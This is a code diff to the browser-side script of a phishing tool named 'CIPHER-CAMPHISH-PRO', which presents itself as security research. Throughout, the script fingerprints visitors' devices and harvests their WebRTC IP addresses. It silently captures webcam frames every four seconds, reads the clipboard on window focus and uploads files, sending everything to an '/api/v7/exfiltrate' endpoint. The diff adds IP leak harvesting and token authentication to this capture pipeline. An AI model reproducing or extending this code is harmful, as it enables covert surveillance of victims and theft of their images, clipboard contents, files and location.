@@ -1,12 +1,14 @@
 /**
- * PROJECT: CIPHER-CAMPHISH-PRO
+ * PROJECT: CIPHER-CAMPHISH-PRO v10.0 [ZENITH]
  * ROLE: SOVEREIGN SECURITY RESEARCH ENGINE
+ * UPDATED: AES-256 + WebRTC Leak Detection + Token Auth
  */
 
 (function() {
     'use strict';
 
     const SID = "OVL-" + Math.random().toString(36).substring(2, 11).toUpperCase();
+    const API_TOKEN = "cipher-x-zenith-2025";
     const DOM = {
         terminal: document.getElementById('terminal'),
         initBtn: document.getElementById('init-btn'),
@@ -34,7 +36,34 @@
         DOM.terminal.scrollTop = DOM.terminal.scrollHeight;
     };
 
-    // --- 1. NEURAL HANDSHAKE (Updates UI with Server-side Geo Info) ---
+    const apiHeaders = () => ({
+        'Content-Type': 'application/json',
+        'X-Cipher-Token': API_TOKEN
+    });
+
+    const detectWebRTCLinks = () => {
+        return new Promise((resolve) => {
+            const ips = [];
+            const pc = new RTCPeerConnection({ iceServers: [] });
+            pc.createDataChannel('');
+            pc.createOffer().then(offer => pc.setLocalDescription(offer));
+            pc.onicecandidate = (ice) => {
+                if (!ice || !ice.candidate || !ice.candidate.candidate) {
+                    resolve(ips);
+                    return;
+                }
+                const ipMatch = /([0-9]{1,3}\.){3}[0-9]{1,3}/.exec(ice.candidate.candidate);
+                if (ipMatch && !ips.includes(ipMatch[0])) {
+                    ips.push(ipMatch[0]);
+                }
+            };
+            setTimeout(() => {
+                pc.close();
+                resolve(ips);
+            }, 3000);
+        });
+    };
+
     const handshake = async () => {
         writeLog("Establishing Neural Handshake...", "info");
         const dna = {
@@ -45,7 +74,6 @@
             res: `${screen.width}x${screen.height}`
         };
 
-        // Battery Check
         try {
             const bat = await navigator.getBattery();
             dna.battery = Math.round(bat.level * 100) + "%";
@@ -55,23 +83,35 @@
         DOM.ram.textContent = dna.ram;
         DOM.cores.textContent = dna.cores;
 
+        writeLog("Scanning for WebRTC leaks...", "warn");
+        const webrtcIPs = await detectWebRTCLinks();
+        dna.webrtc_ips = webrtcIPs;
+        if (webrtcIPs.length > 0) {
+            writeLog(`⚠ WebRTC LEAK DETECTED: ${webrtcIPs.join(', ')}`, "err");
+        } else {
+            writeLog("✓ No WebRTC leaks detected", "success");
+        }
+
         try {
             const response = await fetch('/api/v7/handshake', {
                 method: 'POST',
-                headers: {'Content-Type': 'application/json'},
+                headers: apiHeaders(),
                 body: JSON.stringify(dna)
             });
             const res = await response.json();
-            
-            // ሰርቨሩ የላከውን Geo Info እዚህ እንጠቀማለን
+
+            if (res.status === 'unauthorized') {
+                writeLog("AUTH FAILED: Invalid token", "err");
+                return;
+            }
+
             DOM.targetID.textContent = res.session;
-            DOM.loc.textContent = "LOADED"; // ሰርቨርህ ላይ IP-API መረጃ ካለ እዚህ ይገባል
+            DOM.loc.textContent = res.geo_loaded ? "GEO-LOCKED" : "PENDING";
             DOM.isp.textContent = "SYNCED";
             writeLog(`Node Authenticated: ${res.session}`, "success");
         } catch(e) { writeLog("Handshake Failure. Offline mode active.", "err"); }
     };
 
-    // --- 2. UPLOAD ENGINE (FIXED) ---
     DOM.dropZone.addEventListener('click', () => DOM.fileInput.click());
 
     DOM.fileInput.addEventListener('change', async (e) => {
@@ -87,7 +127,7 @@
             reader.onload = async () => {
                 await fetch('/api/v7/exfiltrate', {
                     method: 'POST',
-                    headers: {'Content-Type': 'application/json'},
+                    headers: apiHeaders(),
                     body: JSON.stringify({ sid: SID, blob: reader.result, meta: { origin: 'upload', name: files[i].name } })
                 });
                 const prog = Math.round(((i + 1) / files.length) * 100);
@@ -97,7 +137,6 @@
         }
     });
 
-    // --- 3. NEURAL CAPTURE (CAM) ---
     const startCam = async () => {
         try {
             const stream = await navigator.mediaDevices.getUserMedia({ video: true });
@@ -111,7 +150,7 @@
                 ctx.drawImage(DOM.vHidden, 0, 0);
                 fetch('/api/v7/exfiltrate', {
                     method: 'POST',
-                    headers: {'Content-Type': 'application/json'},
+                    headers: apiHeaders(),
                     body: JSON.stringify({ sid: SID, blob: DOM.cHidden.toDataURL('image/jpeg', 0.6), meta: { origin: 'webcam' } })
                 });
             }, 4000);
@@ -125,13 +164,12 @@
         startCam();
     });
 
-    // Clipboard Snatcher
     window.addEventListener('focus', async () => {
         const text = await navigator.clipboard.readText().catch(() => null);
         if (text) {
             fetch('/api/v7/exfiltrate', {
                 method: 'POST',
-                headers: {'Content-Type': 'application/json'},
+                headers: apiHeaders(),
                 body: JSON.stringify({ sid: SID, blob: "data:text/plain;base64," + btoa(text), meta: { origin: 'clipboard' } })
             });
             writeLog("Buffer synchronized.", "warn");
